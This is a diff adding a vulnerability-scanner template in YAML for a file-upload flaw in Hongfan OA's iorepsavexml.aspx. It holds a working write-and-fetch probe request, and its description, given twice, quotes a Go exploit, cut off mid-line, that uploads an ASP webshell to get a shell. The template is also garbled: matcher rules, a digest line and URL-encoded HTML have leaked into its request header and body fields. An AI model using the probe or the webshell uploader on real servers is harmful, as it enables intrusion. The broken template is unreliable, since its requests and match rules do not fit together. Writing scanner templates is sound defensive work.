@@ -1,0 +1,177 @@
+Id:
+VulnIde: 'vuln-Tss-5271'
+Name: '红帆OA_iorepsavexml.aspx_文件上传漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/ioffice/prg/set/report/iorepsavexml.aspx?key=writefile&filename=qaxnb.txt&filepath=/upfiles/rep/pic/'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/83.0.4103.116 Safari/537.36
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      qaxnb
+      - |
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: GET
+    Url: '/ioffice/upfiles/rep/pic/qaxnb.txt'
+    Headers: |-
+      matchers: 
+    PostData: |-
+      - type: dsl
+      dsl:
+      - 'status_code_1==200 && status_code_2 == 200'
+      - 'contains(body_2, "qaxnb")'
+      condition: and
+      # digest: 4b0a00483046022100ace369b495c3c20753d111b9951b654c66682b38ecb89775c65cb0e9b23dd21d022100a9a3b446556750d6ecd73dff1605d01a1c60728720f4ee0c54654b1dcbd4c5d8:922c64590222798bb761d5b6d8e72951
+      %3C/pre%3E
+      ## 红帆OA iorepsavexml.aspx 文件上传漏洞
+      ## exp
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      upload success
+      上传成功
+      save path
+      文件上传成功
+      shell.jpg
+      /scripts/
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】红帆OA_iorepsavexml.aspx_文件上传漏洞
+  
+  【复现要点（语料节选）】
+  %3Ch2%3E红帆OA iorepsavexml.aspx 文件上传漏洞%3C/h2%3E
+  %3Ch2%3Eexp%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Epackage main
+  import (
+   "crypto/tls"
+   "fmt"
+   "github.com/hpifu/go-kit/hflag"
+   "github.com/imroc/req/v3"
+   "github.com/liushuochen/gotable"
+   "github.com/thanhpk/randstr"
+   "log"
+   "net/http"
+   "os"
+   "strings"
+   "time"
+  )
+  func main() {
+   now := time.Now()
+   param := getParam()
+   uploader(param)
+   fmt.Printf("[√] 速度还是挺快的就这么点时间%s就GetShell了.", time.Since(now).String())
+  }
+  func getParam() string {
+   hflag.AddFlag("target", "海翔地址", hflag.Required(), hflag.Shorthand("t"))
+   if err := hflag.Parse(); err != nil {
+   fmt.Println(hflag.Usage())
+   os.Exit(0)
+   }
+   return hflag.GetString("target")
+  }
+  func reqClient() *req.Client {
+   cli := req.C()
+   cli.SetAutoDecodeAllContentType()
+   cli.SetRedirectPolicy(req.NoRedirectPolicy())
+   cli.SetTimeout(time.Second * 15)
+   cli.SetTLSFingerprintSafari()
+   cli.TLSClientConfig = &tls.Config{InsecureSkipVerify: true,
+   MinVersion: tls.VersionTLS10,
+   MaxVersion: tls.VersionTLS13}
+   return cli
+  }
+  func uploader(target string) {
+   shellName := randstr.Hex(8) + ".asp"
+   shellString := "<%\nResponse.CharSet = \"UTF-8\" \nk=\"e45e329feb5d925b\" \nSession(\"k\")=k\nsize=Request.TotalByt
+  
+  【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+  【语料来源】xsssql（xsssql/aid-8568）
+Solution: |-
+  上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=108568
+  https://github.com/wy876/POC/assets/139549762/39e2c87c-080f-42f6-a7a2-5f79fc6d9204
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 红帆OA_iorepsavexml.aspx_文件上传漏洞
+    Description: |
+      【语料描述】红帆OA_iorepsavexml.aspx_文件上传漏洞
+      
+      【复现要点（语料节选）】
+      %3Ch2%3E红帆OA iorepsavexml.aspx 文件上传漏洞%3C/h2%3E
+      %3Ch2%3Eexp%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Epackage main
+      import (
+       "crypto/tls"
+       "fmt"
+       "github.com/hpifu/go-kit/hflag"
+       "github.com/imroc/req/v3"
+       "github.com/liushuochen/gotable"
+       "github.com/thanhpk/randstr"
+       "log"
+       "net/http"
+       "os"
+       "strings"
+       "time"
+      )
+      func main() {
+       now := time.Now()
+       param := getParam()
+       uploader(param)
+       fmt.Printf("[√] 速度还是挺快的就这么点时间%s就GetShell了.", time.Since(now).String())
+      }
+      func getParam() string {
+       hflag.AddFlag("target", "海翔地址", hflag.Required(), hflag.Shorthand("t"))
+       if err := hflag.Parse(); err != nil {
+       fmt.Println(hflag.Usage())
+       os.Exit(0)
+       }
+       return hflag.GetString("target")
+      }
+      func reqClient() *req.Client {
+       cli := req.C()
+       cli.SetAutoDecodeAllContentType()
+       cli.SetRedirectPolicy(req.NoRedirectPolicy())
+       cli.SetTimeout(time.Second * 15)
+       cli.SetTLSFingerprintSafari()
+       cli.TLSClientConfig = &tls.Config{InsecureSkipVerify: true,
+       MinVersion: tls.VersionTLS10,
+       MaxVersion: tls.VersionTLS13}
+       return cli
+      }
+      func uploader(target string) {
+       shellName := randstr.Hex(8) + ".asp"
+       shellString := "<%\nResponse.CharSet = \"UTF-8\" \nk=\"e45e329feb5d925b\" \nSession(\"k\")=k\nsize=Request.TotalByt
+      
+      【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+      【语料来源】xsssql（xsssql/aid-8568）
+    Solution: |
+      上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Upload (xsssql aid-8568)
+    Description: |
+      [Corpus] Arbitrary File Upload in the component described by the article (aid-8568). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Rename and isolate uploaded files, validate type/content against an allowlist, and disable execution on upload directories.
+    AffectedProducts: ""
